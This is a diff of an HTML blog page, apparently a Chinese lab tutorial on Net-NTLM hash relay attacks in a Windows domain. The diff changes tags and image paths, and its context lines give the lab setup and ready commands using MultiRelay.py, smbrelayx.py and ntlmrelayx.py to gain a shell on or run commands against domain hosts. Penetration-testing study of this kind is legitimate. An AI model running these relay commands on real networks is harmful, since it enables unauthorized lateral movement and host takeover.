@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透,NTLM,哈希," />
+    <meta name="keywords" content="域渗透,域渗透,横向移动," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+            域渗透
           </a>
       </span>
     
@@ -258,24 +258,24 @@
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">域：wtf.com</span><br><span class="line">攻击者主机kali ip：192.168.216.128</span><br><span class="line">server 2008 R2  域控ip： 192.168.216.160</span><br><span class="line">server 2008 R2  域内web服务主机ip(已拿下的主机权限，以普通域用户登录)： 192.168.216.140</span><br><span class="line">win7  域内主机ip： 192.168.216.139</span><br></pre></td></tr></table></figure>
 
 <p>在攻击机上先修改Responder.conf 配置文件的SMB，HTTP 为Off</p>
-<p><img src="/images/notes/047/image-20220724104717000.png" alt="image-20220724104717000"></p>
+<p><img src="/images/notes/045/image-20220724104717000.png" alt="image-20220724104717000"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">sudo python3 MultiRelay.py -t 192.168.216.139 -u ALL</span><br><span class="line"></span><br><span class="line">进行Net-ntlm hash 中间人重放攻击，控制web服务主机（192.168.216.140）向攻击者发送Net-ntlm hash，攻击者拿web服务主机发来的Net-ntlm hash 去请求域内的 win7（192.168.216.139），获取稳定的shell</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/047/image-20220724104717001.jpg" alt="image-20220724104717001"></p>
+<p><img src="/images/notes/045/image-20220724104717001.jpg" alt="image-20220724104717001"></p>
 <p>受害者主机向攻击者发起smb</p>
-<p><img src="/images/notes/047/image-20220724104717002.png" alt="image-20220724104717002"></p>
+<p><img src="/images/notes/045/image-20220724104717002.png" alt="image-20220724104717002"></p>
 <p>攻击者kali 向 win7 重放 Net-ntlm hash成功返回一个shell</p>
-<p><img src="/images/notes/047/image-20220724104717003.jpg" alt="image-20220724104717003"></p>
+<p><img src="/images/notes/045/image-20220724104717003.jpg" alt="image-20220724104717003"></p>
 <p>在测试发现（必须有一方当前是以域账号登录的），才可以重放攻击成功，否则出现这种情况</p>
-<p><img src="/images/notes/047/image-20220724104717004.png" alt="image-20220724104717004"></p>
+<p><img src="/images/notes/045/image-20220724104717004.png" alt="image-20220724104717004"></p>
 <h3 id="利用impacket-工具包进行重放Net-ntlm-hash-攻击"><a href="#利用impacket-工具包进行重放Net-ntlm-hash-攻击" class="headerlink" title="利用impacket 工具包进行重放Net-ntlm hash 攻击"></a>利用impacket 工具包进行重放Net-ntlm hash 攻击</h3><h4 id="通过-smbrelayx-py-进行执行命令-查看ip地址"><a href="#通过-smbrelayx-py-进行执行命令-查看ip地址" class="headerlink" title="通过 smbrelayx.py 进行执行命令 查看ip地址"></a>通过 smbrelayx.py 进行执行命令 查看ip地址</h4><p>受害者主机向攻击者发起smb请求</p>
-<p><img src="/images/notes/047/image-20220724104717005.png" alt="image-20220724104717005"></p>
+<p><img src="/images/notes/045/image-20220724104717005.png" alt="image-20220724104717005"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sudo python3 smbrelayx.py -h 192.168.216.139 -c ipconfig</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/047/image-20220724104717006.png" alt="image-20220724104717006"></p>
+<p><img src="/images/notes/045/image-20220724104717006.png" alt="image-20220724104717006"></p>
 <h4 id="通过-ntlmrelayx-py-执行命令"><a href="#通过-ntlmrelayx-py-执行命令" class="headerlink" title="通过 ntlmrelayx.py 执行命令"></a>通过 ntlmrelayx.py 执行命令</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">sudo python3  ntlmrelayx.py -t smb://192.168.216.139 -c ipconfig -smb2support</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/047/image-20220724104717007.png" alt="image-20220724104717007"></p>
+<p><img src="/images/notes/045/image-20220724104717007.png" alt="image-20220724104717007"></p>
 
     </div>
   </div>
@@ -322,14 +322,8 @@
           </span>
           
           <span class="span--tag">
-            <a href="/tags/NTLM/">
-              #NTLM
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E5%93%88%E5%B8%8C/">
-              #哈希
+            <a href="/tags/%E6%A8%AA%E5%90%91%E7%A7%BB%E5%8A%A8/">
+              #横向移动
             </a>
           </span>
           
